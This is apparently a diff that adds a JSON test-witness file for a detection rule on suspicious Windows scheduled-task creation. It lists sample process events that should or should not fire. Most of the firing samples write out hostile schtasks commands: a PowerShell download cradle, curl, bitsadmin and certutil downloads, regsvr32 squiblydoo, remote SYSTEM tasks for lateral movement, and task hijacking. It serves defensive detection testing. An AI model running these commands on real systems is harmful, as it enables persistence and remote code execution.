@@ -1,0 +1,367 @@
+{
+ "automaton": {
+  "atoms": 6,
+  "classes": 37,
+  "fields": 3,
+  "states": 226,
+  "tests": 21
+ },
+ "automaton_sha256": "55865547a74c1641235bb37574b3d7997c73b3a283124ef2a97c693407fdfec2",
+ "digest": "4815fbb82689f3af0b745878fb7a41232608dcf2debfc7d60a875edf29dcf32b",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1053.005_schtasks_suspicious_creation",
+ "rule_file": "detect/detections/T1053.005_schtasks_suspicious_creation/rule.yml",
+ "rule_sha256": "ff564f7def9cbef0f2ed308cbeef2d2e42ee487d7c9238e8c4ce8ade30bc1855",
+ "witnesses": [
+  {
+   "event": {
+    "CommandLine": "cmd /change",
+    "Image": "\\schtasks.exe"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd /chang",
+    "Image": "\\schtasks.exe"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /sc onlogon /tn \"OneDrive Sync\" /tr \"C:\\Users\\bob\\AppData\\Roaming\\sync.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "payload in AppData"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /Create /SC MINUTE /MO 30 /TN Updater /TR \"powershell -w hidden -c iex(iwr http://10.0.0.5/a.ps1)\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "_case": "powershell download cradle"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /s FS01 /ru SYSTEM /tn t1 /tr C:\\Windows\\svc.exe /sc once /st 00:00",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "remote task as SYSTEM (lateral movement)"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /ru \"SYSTEM\" /tn t2 /tr C:\\Windows\\svc.exe /sc once /st 00:00 /s FS02",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "/RU before /S with quoted \"SYSTEM\""
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /s 10.10.5.20 /ru \"NT AUTHORITY\\SYSTEM\" /tn t3 /tr C:\\Windows\\svc.exe /sc onstart",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "remote task as NT AUTHORITY\\SYSTEM"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Upd /tr \"%TEMP%\\upd.exe\" /sc onlogon",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action in %TEMP%"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn MicrosoftEdgeUpd /tr \"%APPDATA%\\Microsoft\\msedge.exe\" /sc hourly",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action in %APPDATA%"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Maint /tr \"powershell -nop -w hidden -File C:\\Windows\\Tasks\\m.ps1\" /sc daily /st 03:00",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "powershell action running a script from C:\\Windows\\Tasks"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Cleanup /tr \"cmd /c start /min C:\\PerfLogs\\run.exe\" /sc onstart /ru SYSTEM",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "cmd /c action"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Cleanup2 /tr \"cmd.exe /c C:\\PerfLogs\\r.exe\" /sc onidle /i 10",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "cmd.exe /c action"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Updater /tr \"mshta \\\\fs01\\pub\\update.hta\" /sc onlogon",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "mshta action loading a remote HTA"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Logon /tr \"wscript.exe //B C:\\PerfLogs\\s.vbs\" /sc onlogon",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "wscript action"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Inventory /tr \"cscript //nologo C:\\PerfLogs\\c.js\" /sc daily",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "cscript action"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Reg /tr \"regsvr32 /s /n /u /i:\\\\10.0.0.8\\pub\\file.sct scrobj.dll\" /sc onlogon",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "regsvr32 squiblydoo action"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Bits /tr \"bitsadmin /transfer j http://203.0.113.7/a.exe C:\\PerfLogs\\a.exe\" /sc once /st 23:00",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action downloading over http://"
+   },
+   "fires": true,
+   "name": "true_positive #15"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Curl /tr \"curl.exe -o C:\\PerfLogs\\b.exe https://203.0.113.7/b.exe\" /sc once /st 23:30",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action downloading over https://"
+   },
+   "fires": true,
+   "name": "true_positive #16"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /change /tn \"\\Microsoft\\Windows\\WindowsUpdate\\Scheduled Start\" /tr \"C:\\Users\\Public\\wu.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "existing task hijacked with /change"
+   },
+   "fires": true,
+   "name": "true_positive #17"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /create /tn rasd_1a2b3c4d /sc once /st 23:59 /f /tr \"cmd /c echo rasd_1a2b3c4d > %TEMP%\\rasd_1a2b3c4d.txt\"",
+    "Computer": "LAB-WS01.lab.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "OriginalFileName": "schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "User": "LAB\\labuser",
+    "_case": "red: scheduled_task_creation emulation (schtasks)"
+   },
+   "fires": true,
+   "name": "true_positive #18"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks \"/create\" /sc onlogon /tn Updater /tr \"C:\\Users\\Public\\u.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "quoted \"/create\" switch"
+   },
+   "fires": true,
+   "name": "true_positive #19"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /sc onlogon /tn Core /tr \"pwsh -nop -w hidden -File C:\\PerfLogs\\c.ps1\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action runs PowerShell 7 (pwsh)"
+   },
+   "fires": true,
+   "name": "true_positive #20"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /sc daily /tn Shell /tr \"rundll32.exe C:\\PerfLogs\\s.dll,Start\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action proxies a DLL through rundll32"
+   },
+   "fires": true,
+   "name": "true_positive #21"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /sc once /st 23:00 /tn Cert /tr \"certutil -urlcache -f -split hxxp C:\\PerfLogs\\c.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action downloads with certutil"
+   },
+   "fires": true,
+   "name": "true_positive #22"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /sc once /st 23:00 /tn Bits2 /tr \"bitsadmin /transfer j C:\\PerfLogs\\b.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action transfers with bitsadmin"
+   },
+   "fires": true,
+   "name": "true_positive #23"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn Curl2 /tr \"curl.exe -o C:\\PerfLogs\\d.exe http://203.0.113.7/d.exe\" /sc once /st 23:45",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "action fetches over plain http with curl"
+   },
+   "fires": true,
+   "name": "true_positive #24"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /query /fo LIST /v",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "query only"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /tn \"VendorUpdate\" /tr \"C:\\Program Files\\Vendor\\update.exe\" /sc daily",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Program Files\\Vendor\\installer.exe",
+    "_case": "vendor updater in Program Files"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /s FS01 /ru CORP\\svc_reports /tn Reports /tr \"C:\\Program Files\\Reports\\run.exe\" /sc daily",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "remote task as a named service account (not SYSTEM)"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /create /ru SYSTEM /sc daily /tn Defrag /tr \"C:\\Program Files\\Vendor\\defrag.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Program Files\\Vendor\\installer.exe",
+    "_case": "local SYSTEM task, /sc is not /s"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "CommandLine": "schtasks /delete /tn \"\\Microsoft\\Windows\\PowerShell\\ScheduledJobs\\Cleanup\" /f",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "deleting PowerShell scheduled jobs (no /create, no /change)"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Program Files\\Vendor\\backup.exe\" /create /config C:\\ProgramData\\Vendor\\job.xml",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\Vendor\\backup.exe",
+    "ParentImage": "C:\\Program Files\\Vendor\\console.exe",
+    "_case": "another tool with a /create switch (not schtasks)"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  }
+ ]
+}
